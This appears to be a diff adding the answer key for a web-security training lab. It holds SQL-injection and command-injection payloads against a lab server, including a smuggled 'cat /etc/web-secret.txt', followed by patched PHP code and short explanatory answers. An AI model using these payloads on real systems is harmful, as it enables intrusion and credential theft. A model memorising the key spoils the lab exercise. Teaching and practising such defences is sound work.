@@ -1,0 +1,42 @@
+# Answer key for web-flaws.
+- - on: attacker
+    run: |
+      curl -s 'http://10.0.0.10:{{port}}/index.php?name=guest' | tail -1 | cut -d' ' -f2 > /home/student/role.txt
+- - on: attacker
+    run: |
+      curl -s -G 'http://10.0.0.10:{{port}}/index.php' --data-urlencode "name=x' union select pw, role from users where name='admin' -- " \
+        | grep ': owner$' | cut -d: -f1 > /home/student/admin-pw.txt
+- - on: attacker
+    run: |
+      curl -s -G 'http://10.0.0.10:{{port}}/ping.php' --data-urlencode 'host=127.0.0.1; cat /etc/web-secret.txt' \
+        | tail -1 > /home/student/secret.txt
+- - on: web
+    run: |
+      sudo tee /srv/app/index.php > /dev/null <<'EOT'
+      <?php
+      // Looks up one user and prints "name: role".
+      header('Content-Type: text/plain');
+      $db = new PDO('sqlite:/srv/app/app.db');
+      $name = $_GET['name'] ?? '';
+      $stmt = $db->prepare("select name, role from users where name = ?");
+      $stmt->execute([$name]);
+      foreach ($stmt as $row) {
+          echo $row['name'], ": ", $row['role'], "\n";
+      }
+      EOT
+      grep prepare /srv/app/index.php
+- - on: web
+    run: |
+      sudo tee /srv/app/ping.php > /dev/null <<'EOT'
+      <?php
+      // Pings a host once and prints the result.
+      header('Content-Type: text/plain');
+      $host = $_GET['host'] ?? '';
+      if (!preg_match('/^[A-Za-z0-9.-]+$/', $host)) { echo "Bad input\n"; exit; }
+      echo shell_exec("ping -c1 -W1 " . escapeshellarg($host) . " 2>&1");
+      EOT
+      grep escapeshellarg /srv/app/ping.php
+- - answers:
+      - It looks for a user whose name is exactly that whole text, and finds nobody.
+      - "An allow-list only has to name the few characters that are actually valid for the input (letters, digits, dots and dashes for a host name), so it is correct and safe by construction. A block-list has to think of every dangerous character or sequence in advance, and it is easy to miss one (such as a newline, a backtick, or a shell feature nobody thought of), so an attacker only has to find the one thing the list forgot."
+      - "The web server ran the ping command as root, so the injected command could read any file on the machine, not just the files the web application itself needed. Running the web server (and the command it shells out to) as a low-privilege account with no reason to read /etc/web-secret.txt would limit the damage even if the command injection itself was never found and fixed."
